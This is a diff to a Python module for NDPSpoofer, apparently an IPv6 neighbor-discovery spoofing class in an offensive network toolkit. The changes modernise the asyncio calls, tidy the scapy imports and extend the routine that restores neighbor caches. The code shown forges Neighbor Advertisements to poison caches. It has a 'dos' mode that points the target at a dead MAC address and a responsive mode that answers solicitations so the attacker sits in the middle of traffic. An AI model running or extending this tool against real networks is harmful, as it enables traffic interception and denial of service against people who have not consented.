@@ -20,7 +20,7 @@ from __future__ import annotations
 import asyncio
 import random
 import time
-from typing import Optional, List, TYPE_CHECKING
+from typing import TYPE_CHECKING, Optional
 
 from rich.console import Console
 
@@ -105,7 +105,7 @@ class NDPSpoofer:
 
     async def _poison_loop(self, iface: str) -> None:
         """Send NDP NA poison packets periodically."""
-        loop = asyncio.get_event_loop()
+        loop = asyncio.get_running_loop()
         count = 0
 
         while not self._stop_event.is_set():
@@ -128,7 +128,7 @@ class NDPSpoofer:
 
     async def _run_responsive(self, iface: str) -> None:
         """Sniff NS and respond immediately with forged NA."""
-        self._loop = asyncio.get_event_loop()
+        self._loop = asyncio.get_running_loop()
         try:
             from scapy.all import AsyncSniffer
             sniffer = AsyncSniffer(
@@ -143,7 +143,7 @@ class NDPSpoofer:
             while not self._stop_event.is_set():
                 try:
                     pkt = await asyncio.wait_for(self._ns_queue.get(), timeout=0.5)
-                    loop = asyncio.get_event_loop()
+                    loop = asyncio.get_running_loop()
                     await loop.run_in_executor(None, self._respond_to_ns, pkt, iface)
                 except asyncio.TimeoutError:
                     pass
@@ -155,7 +155,7 @@ class NDPSpoofer:
 
     async def _ns_sniffer(self, iface: str) -> None:
         """Background NS sniffer for responsive poisoning in mitm mode."""
-        self._loop = asyncio.get_event_loop()
+        self._loop = asyncio.get_running_loop()
         try:
             from scapy.all import AsyncSniffer
             sniffer = AsyncSniffer(
@@ -187,10 +187,7 @@ class NDPSpoofer:
     def _respond_to_ns(self, pkt, iface: str) -> None:
         """Respond to a specific NS with a forged NA."""
         try:
-            from scapy.all import (
-                Ether, IPv6, ICMPv6ND_NA, ICMPv6NDOptDstLLAddr,
-                ICMPv6ND_NS, sendp
-            )
+            from scapy.all import Ether, ICMPv6ND_NA, ICMPv6ND_NS, ICMPv6NDOptDstLLAddr, IPv6, sendp
             ns = pkt[ICMPv6ND_NS]
             target_addr = ns.tgt
             requester   = pkt["IPv6"].src
@@ -217,9 +214,7 @@ class NDPSpoofer:
     def _send_poison_na(self, iface: str) -> None:
         """Send forged Neighbor Advertisement packets."""
         try:
-            from scapy.all import (
-                Ether, IPv6, ICMPv6ND_NA, ICMPv6NDOptDstLLAddr, sendp
-            )
+            from scapy.all import Ether, ICMPv6ND_NA, ICMPv6NDOptDstLLAddr, IPv6, sendp
 
             dead_mac = "de:ad:be:ef:00:00"
             src_mac  = dead_mac if self.mode == "dos" else self.attacker_mac
@@ -261,27 +256,37 @@ class NDPSpoofer:
     async def _restore(self, iface: str) -> None:
         """Send genuine NAs to restore neighbor caches."""
         console.print("  [*] Restoring NDP neighbor caches...")
-        loop = asyncio.get_event_loop()
+        loop = asyncio.get_running_loop()
         await loop.run_in_executor(None, self._send_restore_na, iface)
         console.print("  [green]✓ NDP tables restored[/green]")
 
     def _send_restore_na(self, iface: str) -> None:
         try:
-            from scapy.all import (
-                Ether, IPv6, ICMPv6ND_NA, ICMPv6NDOptDstLLAddr, sendp
-            )
+            from scapy.all import Ether, ICMPv6ND_NA, ICMPv6NDOptDstLLAddr, IPv6, sendp
             target_mac_v6 = self._resolve_mac_v6(iface, self.target_ipv6)
             gw_mac_v6     = self._resolve_mac_v6(iface, self.gateway_ipv6)
 
             for _ in range(3):
-                if target_mac_v6 and self.target_ipv6 and self.gateway_ipv6:
-                    na = (
+                # Restore everyone's cache entry for the target's IPv6.
+                if target_mac_v6 and self.target_ipv6:
+                    na_target = (
                         Ether(dst="ff:ff:ff:ff:ff:ff", src=target_mac_v6)
                         / IPv6(src=self.target_ipv6, dst="ff02::1")
-                        / ICMPv6ND_NA(tgt=self.target_ipv6, O=1)
+                        / ICMPv6ND_NA(tgt=self.target_ipv6, R=0, S=0, O=1)
                         / ICMPv6NDOptDstLLAddr(lladdr=target_mac_v6)
                     )
-                    sendp(na, iface=iface, verbose=False)
+                    sendp(na_target, iface=iface, verbose=False)
+
+                # Restore the victim's cache entry for the gateway's IPv6 —
+                # without this the target keeps pointing the gateway at us.
+                if gw_mac_v6 and self.gateway_ipv6:
+                    na_gw = (
+                        Ether(dst="ff:ff:ff:ff:ff:ff", src=gw_mac_v6)
+                        / IPv6(src=self.gateway_ipv6, dst="ff02::1")
+                        / ICMPv6ND_NA(tgt=self.gateway_ipv6, R=1, S=0, O=1)
+                        / ICMPv6NDOptDstLLAddr(lladdr=gw_mac_v6)
+                    )
+                    sendp(na_gw, iface=iface, verbose=False)
                 time.sleep(0.1)
         except Exception:
             pass
@@ -337,7 +342,7 @@ class NDPSpoofer:
     def _resolve_mac_v6(iface: str, ipv6: str) -> Optional[str]:
         """Resolve IPv6 → MAC via NDP solicitation."""
         try:
-            from scapy.all import Ether, IPv6, ICMPv6ND_NS, srp
+            from scapy.all import Ether, ICMPv6ND_NS, IPv6, srp
             ans, _ = srp(
                 Ether(dst="ff:ff:ff:ff:ff:ff")
                 / IPv6(dst=ipv6)
